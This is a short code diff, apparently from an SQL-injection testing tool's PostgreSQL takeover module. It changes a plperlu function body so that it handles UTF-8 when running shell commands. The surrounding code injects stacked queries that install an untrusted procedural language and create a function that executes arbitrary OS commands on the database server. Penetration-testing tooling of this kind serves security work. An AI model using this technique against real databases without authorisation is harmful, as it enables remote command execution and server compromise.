@@ -155,7 +155,7 @@ class Takeover(GenericTakeover):
                 func = randomStr(lowercase=True)
 
                 for language, body in (("plpython3u", "import subprocess; return subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE).communicate()[0].decode('utf8', 'replace')"),
-                                       ("plperlu", "return `$_[0]`;")):
+                                       ("plperlu", "my $c = $_[0]; utf8::encode($c); my $r = `$c`; utf8::decode($r); return $r;")):
                     inject.goStacked("CREATE EXTENSION IF NOT EXISTS %s" % language, silent=True)
                     inject.goStacked("CREATE OR REPLACE FUNCTION %s(cmd text) RETURNS text AS $$ %s $$ LANGUAGE %s" % (func, body, language), silent=True)
 
